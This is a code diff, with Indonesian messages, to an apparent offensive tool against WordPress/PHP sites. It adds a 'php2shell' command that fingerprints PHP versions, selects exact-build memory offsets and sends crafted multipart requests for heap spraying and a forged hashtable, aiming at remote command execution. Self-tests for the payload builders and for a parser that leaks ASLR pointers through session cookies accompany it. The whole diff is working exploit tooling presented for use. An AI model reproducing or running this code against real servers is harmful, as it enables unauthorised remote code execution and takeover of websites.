@@ -393,6 +393,59 @@ function cmd_stack(Http $h, array $opts) {
     print_stack($fp, $hits);
 }
 
+function cmd_php2shell(Http $h, array $opts) {
+    record('target', $h->base);
+    $wp = detect_wordpress($h);
+    $home = $wp['home']['body'];
+    $fp = stack_fp($h, $wp, $home);
+    record('stack', $fp);
+
+    head('PHP2SHELL — GATE');
+    $pv = $fp['php_version'] ?? null;
+    if ($pv !== null) ok('PHP ' . $pv . ' (' . (($fp['php_src'] ?? '') ?: '?') . ')');
+    else warn('PHP: versi tidak ketahuan (X-Powered-By disembunyikan, probe phpinfo kosong)');
+    $srv = $fp['server'] ?? [];
+    if (!empty($srv['product'])) ok('web server: ' . $srv['product'] . (!empty($srv['version']) ? ' ' . $srv['version'] : ' (versi disembunyikan)'));
+    else warn('web server: tidak terdeteksi');
+
+    $gate = p2s_gate($fp);
+    record('php2shell_gate', $gate);
+    if ($gate['state'] === 'safe') {
+        bad('PHP ' . $gate['version'] . ' sudah di luar rentang php2shell (fixed 8.2.35 / 8.3.36 / 8.4.27 / 8.5.12; 8.6+ aman)');
+        if (empty($opts['force'])) {
+            record('php2shell', ['ok' => false, 'stage' => 'gate', 'error' => 'versi PHP aman (patched)']);
+            exit(1);
+        }
+        warn('--force: tetap lanjut walau versi kelihatan sudah dipatch');
+    } elseif ($gate['state'] === 'vuln') {
+        ok('PHP ' . $gate['version'] . ' masuk rentang php2shell (CVE-2026-109618 / CVE-2026-109619; fixed 8.2.35/8.3.36/8.4.27/8.5.12)');
+    } else {
+        warn('versi PHP tidak bisa diputuskan dari DB (unknown) — lanjut kalau yakin target rentan');
+    }
+
+    list($prof, $why) = p2s_pick_profile($fp, $opts['profile'] ?? null);
+    if ($prof === null) {
+        bad('tidak ada profil yang bisa dipakai: ' . $why);
+        $cat = array_keys(p2s_catalog());
+        dim('katalog build terkalibrasi (godylockz): ' . implode(', ', $cat));
+        record('php2shell', ['ok' => false, 'stage' => 'profile', 'error' => $why]);
+        exit(1);
+    }
+    ok('profil: ' . $prof['name'] . ' — ' . $why);
+    dim('chain ' . $prof['chain'] . ' · image ' . $prof['image'] . ' · ' . $prof['arch'] . '/' . $prof['distro']
+        . ' · syarat ' . json_encode($prof['req']));
+    $t = p2s_target($h);
+    dim('target raw: ' . $t['scheme'] . '://' . $t['host'] . ':' . $t['port'] . $t['path']);
+    warn('profil ini exact-build (sha256 libphp ' . substr($prof['libphp_sha256'], 0, 12) . '…): offset zif/dtor cuma cocok utk build itu; build beda = salah alamat (biasanya crash worker, bukan RCE)');
+    if (empty($opts['probe']) && empty($opts['fetch']) && empty($opts['cmd'])) {
+        dim('tip: tanpa --fetch eksekusi cmd tidak bisa diverifikasi; contoh: --cmd "id>/var/www/html/p1" --fetch /p1');
+    }
+    $res = p2s_run($h, $prof, $opts);
+    record('php2shell', $res);
+    print_p2s($res, $prof);
+    if (empty($res['ok'])) exit(1);
+}
+
 function cmd_panel(Http $h, array $opts) {
     $shellUrl = shell_resolve($h, $opts);
     if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('panel', null); exit(1); }
@@ -1730,6 +1783,112 @@ function cmd_selftest() {
         && w2s_batch_ok(['body' => '<html>404</html>']) === false;
     $okW2sParse ? ok('w2s parser OK (decode_union marker+hex, nested batch responses[1].body.responses, batch_ok)')
         : bad('w2s parser: ' . json_encode([$w2sNested, w2s_decode_union($w2sFakeScalar, $w2sMarker)]));
+    // 10j) php2shell: DB versi + gate + pilih profil + parser leak + layout ht + builder
+    $p2sIds = function ($pv) {
+        $ids = [];
+        foreach (stack_hits(['php_version' => $pv, 'server' => ['product' => 'apache', 'version' => '2.4.68']]) as $hh) $ids[] = $hh['id'];
+        return $ids;
+    };
+    $okP2sVer = in_array('CVE-2026-109618', $p2sIds('8.4.26'), true)
+        && in_array('CVE-2026-109618', $p2sIds('8.3.35'), true)
+        && !in_array('CVE-2026-109618', $p2sIds('8.4.27'), true)
+        && !in_array('CVE-2026-109618', $p2sIds('8.3.36'), true)
+        && !in_array('CVE-2026-109618', $p2sIds('8.2.35'), true)
+        && !in_array('CVE-2026-109618', $p2sIds('8.5.12'), true)
+        && in_array('CVE-2026-109618', $p2sIds('8.1.33'), true)
+        && !in_array('CVE-2026-109618', $p2sIds('8.6.0'), true);
+    $okP2sVer ? ok('vuln: php2shell 8.4.26/8.3.35/8.1.33 kena, 8.2.35/8.3.36/8.4.27/8.5.12/8.6.0 aman')
+        : bad('php2shell versi DB: ' . json_encode([$p2sIds('8.4.26'), $p2sIds('8.4.27'), $p2sIds('8.6.0')]));
+    $gV = p2s_gate(['php_version' => '8.4.26']);
+    $gS = p2s_gate(['php_version' => '8.4.27']);
+    $gU = p2s_gate(['php_version' => null]);
+    ($gV['state'] === 'vuln' && $gS['state'] === 'safe' && $gU['state'] === 'unknown')
+        ? ok('p2s_gate: 8.4.26 vuln, 8.4.27 safe, tanpa versi unknown')
+        : bad('p2s_gate: ' . json_encode([$gV['state'], $gS['state'], $gU['state']]));
+    list($ppA, $ppAw) = p2s_pick_profile(['php_version' => '8.4.26', 'server' => ['product' => 'apache', 'version' => '2.4.68']]);
+    list($ppN, $ppNw) = p2s_pick_profile(['php_version' => '8.4.27', 'server' => ['product' => 'apache']]);
+    list($ppF, $ppFw) = p2s_pick_profile(['php_version' => '8.4.26', 'server' => ['product' => 'nginx']]);
+    list($ppX, $ppXw) = p2s_pick_profile(['php_version' => '8.4.26', 'server' => ['product' => 'apache']], 'php-8.4.26-mod-php-trixie-amd64');
+    $okP2sPick = $ppA !== null && $ppA['name'] === 'php-8.4.26-mod-php-trixie-amd64'
+        && $ppA['off']['zif'] === 0x465370 && $ppA['off']['dtor'] === 0x65eb60 && $ppA['off']['htdata'] === 0xf8398
+        && $ppA['workers'] === 150 && $ppA['main_bucket_count'] === 87
+        && $ppN === null && $ppF === null && $ppX !== null && $ppX['name'] === 'php-8.4.26-mod-php-trixie-amd64'
+        && p2s_hex('0x465370') === 0x465370 && p2s_hex('zz') === null;
+    $okP2sPick ? ok('p2s_pick_profile: 8.4.26+apache auto -> production_modphp (offset 0x465370/0x65eb60/0xf8398, workers 150 -> 149 holder); nginx/8.4.27 ditolak')
+        : bad('p2s_pick_profile: ' . json_encode([$ppA['name'] ?? null, $ppNw, $ppFw, $ppXw]));
+    list($catA) = p2s_catalog_for_version('8.4.26');
+    $okP2sCat = count(p2s_catalog_for_version('8.4.26')) >= 2 && count(p2s_catalog_for_version('8.4.27')) === 0
+        && in_array('php-8.4.26-mod-php-trixie-amd64', p2s_profile_names(), true)
+        && strlen(p2s_profiles()['php-8.4.26-mod-php-trixie-amd64']['libphp_sha256']) === 64;
+    $okP2sCat ? ok('p2s catalog: 8.4.26 punya profil production + legacy; 8.4.27 kosong; profil production lengkap')
+        : bad('p2s catalog: ' . json_encode([count(p2s_catalog_for_version('8.4.26')), p2s_profile_names()]));
+    $p2sP = p2s_profiles()['php-8.4.26-mod-php-trixie-amd64'];
+    $p2sT1 = p2s_target(new Http('http://127.0.0.1:18110'));
+    $p2sT2 = p2s_target(new Http('http://x/blog'));
+    $p2sT3 = p2s_target(new Http('http://x/blog/index.php'));
+    ($p2sT1['path'] === '/index.php' && $p2sT1['port'] === 18110
+        && $p2sT2['path'] === '/blog/index.php' && $p2sT3['path'] === '/blog/index.php')
+        ? ok('p2s_target: root -> /index.php, subdir -> /blog/index.php, port kebaca')
+        : bad('p2s_target: ' . json_encode([$p2sT1, $p2sT2, $p2sT3]));
+    $p2sHt = p2s_build_ht(0x1000000, 0x2000000, 'id');
+    $p2sU = function ($s, $o, $n) { $a = unpack($n === 8 ? 'P' : 'V', substr($s, $o, $n)); return $a[1]; };
+    $p2sSpr = p2s_spray(384, 0x3000000, 1, 0x107);
+    $okP2sHt = strlen($p2sHt) === 384 && strlen($p2sSpr) === 384
+        && $p2sU($p2sHt, 0x00, 4) === 1 && $p2sU($p2sHt, 0x04, 4) === 7
+        && $p2sU($p2sHt, 0x10, 8) === 0x1000020 && $p2sU($p2sHt, 0x30, 8) === 0x2000000
+        && $p2sU($p2sHt, 0x4C, 4) === 1 && $p2sU($p2sHt, 0x70, 8) === 0x1000080
+        && $p2sU($p2sHt, 0x78, 4) === 6 && $p2sU($p2sHt, 0x80, 4) === 1 && $p2sU($p2sHt, 0x84, 4) === 0x106
+        && $p2sU($p2sHt, 0x90, 8) === 2 && substr($p2sHt, 0x98, 3) === "id\0"
+        && $p2sU($p2sSpr, 8, 4) === 1 && $p2sU($p2sSpr, 12, 4) === 0x0A
+        && $p2sU($p2sSpr, 16, 8) === 0x3000000 && $p2sU($p2sSpr, 24, 4) === 0x107
+        && $p2sU($p2sSpr, 40, 4) === 1 && $p2sU($p2sSpr, 48, 8) === 0x3000000 && substr($p2sSpr, 0, 8) === 'SSSSSSSS';
+    $okP2sHt ? ok('p2s_build_ht + p2s_spray: 384B, pDestructor@0x30=zif, argc@0x4C=1, arg1@0x70, zend_string@0x80, fake ref tiap 32B dari offset 8')
+        : bad('p2s ht/spray: ' . bin2hex(substr($p2sHt, 0x30, 8)) . ' / ' . bin2hex(substr($p2sSpr, 8, 32)));
+    $p2sFill = p2s_forge_fill(10, 2, 0xC8000, 5);
+    $p2sHdr = 2 * 0x1000 - 0x1018;
+    $okP2sFill = strlen($p2sFill) === 10 * 4096 - 25
+        && $p2sU($p2sFill, $p2sHdr, 4) === 0 && $p2sU($p2sFill, $p2sHdr + 4, 4) === 0x16
+        && $p2sU($p2sFill, $p2sHdr + 8, 8) === 0 && $p2sU($p2sFill, $p2sHdr + 0x10, 8) === 0xC8000
+        && substr($p2sFill, $p2sHdr + 0x18, 8) === '/05BBBBB';
+    $okP2sFill ? ok('p2s_forge_fill: G field = pages*4096-25, fake zend_string header di page*0x1000-0x1018 (len 0xC8000, tag /NNBBBBB)')
+        : bad('p2s_forge_fill: ' . bin2hex(substr($p2sFill, $p2sHdr, 32)));
+    $p2sA2 = p2s_a2_body($p2sP);
+    $p2sB2 = p2s_b2_body($p2sP, 0x7f000e480000, 0x7f001065eb60, 'id');
+    $okP2sAB = substr_count($p2sA2, '--' . P2S_BOUNDARY . "\r\n") === 2 + 115 + 880
+        && has($p2sA2, "filename=\"\"\r\nContent-Type: application/octet-stream\r\n\r\n--" . P2S_BOUNDARY)
+        && has($p2sA2, 'name="PHP_SESSION_UPLOAD_PROGRESS"') && has($p2sA2, str_repeat('a', 32))
+        && substr_count($p2sB2, '--' . P2S_BOUNDARY . "\r\n") === 500 + 1 + 2 + 495
+        && has($p2sB2, p2s_build_ht(0x7f000e480000, 0x7f001065eb60, 'id'))
+        && has($p2sB2, pack('V', 1) . "\x0A\0\0\0" . pack('P', 0x7f000e480000))
+        && p2s_nest_name(0, 64, 90) === 'files[R00000' . str_repeat('K', 90) . ']' . str_repeat('[a]', 62);
+    $okP2sAB ? ok('p2s A2/B2 builders: 997 part nested-OOM (880 depth-64 + 115 filler), 998 part spray+ht, nest_name cocok referensi')
+        : bad('p2s A2/B2: parts ' . substr_count($p2sA2, '--' . P2S_BOUNDARY . "\r\n") . '/' . substr_count($p2sB2, '--' . P2S_BOUNDARY . "\r\n"));
+    // parser leak sintetis: 50x dtor (paling sering), 100 pointer id unik, 87 pointer main (delta valid), 87 decoy (delta invalid), 80 kandidat (delta < min)
+    $p2sLib = 0x7f0010000000;
+    $p2sDtor = 0x65eb60;
+    $p2sZdtor = $p2sLib + $p2sDtor;
+    $p2sMainB = $p2sLib - 0x1c00000;
+    $p2sWords = [];
+    for ($i = 0; $i < 50; $i++) $p2sWords[] = $p2sZdtor;
+    for ($i = 0; $i < 100; $i++) $p2sWords[] = 0x7f0352200000 + $i * 0x100;
+    for ($i = 0; $i < 87; $i++) $p2sWords[] = $p2sMainB + 0x1000 + $i * 0x40;
+    for ($i = 0; $i < 87; $i++) $p2sWords[] = 0x7f0356000000 + 0x1000 + $i * 0x40;
+    for ($i = 0; $i < 80; $i++) $p2sWords[] = ($p2sLib - 0x1800000) + 0x1000 + $i * 0x40;
+    for ($i = 0; $i < 10; $i++) $p2sWords[] = 0x7f0010600000 + 0x1000 + $i * 0x40;
+    $p2sPayload = '';
+    foreach ($p2sWords as $w) $p2sPayload .= pack('P', $w);
+    $p2sResp = "HTTP/1.1 200 OK\r\nSet-Cookie: PHPSESSID=" . rawurlencode($p2sPayload) . "\r\nContent-Length: 0\r\n\r\n";
+    $p2sLeak = p2s_parse_leak($p2sResp, $p2sP);
+    $p2sLeakBad = p2s_parse_leak("HTTP/1.1 200 OK\r\nSet-Cookie: PHPSESSID=abc\r\n\r\n", $p2sP);
+    $p2sLeakZero = p2s_parse_leak("HTTP/1.1 200 OK\r\nSet-Cookie: PHPSESSID=" . rawurlencode(str_repeat("\0", 512)) . "\r\n\r\n", $p2sP);
+    $okP2sLeak = !empty($p2sLeak['ok'])
+        && $p2sLeak['decoded'] === strlen($p2sPayload)
+        && $p2sLeak['dtor'] === $p2sZdtor && $p2sLeak['dtor_count'] === 50
+        && $p2sLeak['libphp'] === $p2sLib
+        && count($p2sLeak['mains']) === 1 && $p2sLeak['mains'][0] === $p2sMainB
+        && empty($p2sLeakBad['ok']) && empty($p2sLeakZero['ok']);
+    $okP2sLeak ? ok('p2s_parse_leak: rawurldecode cookie, modus qword = zval_ptr_dtor -> libphp, main bucket count 87 + delta lolos (decoy/short delta dibuang), cookie pendek/0 pointer ditolak')
+        : bad('p2s_parse_leak: ' . json_encode($p2sLeak));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
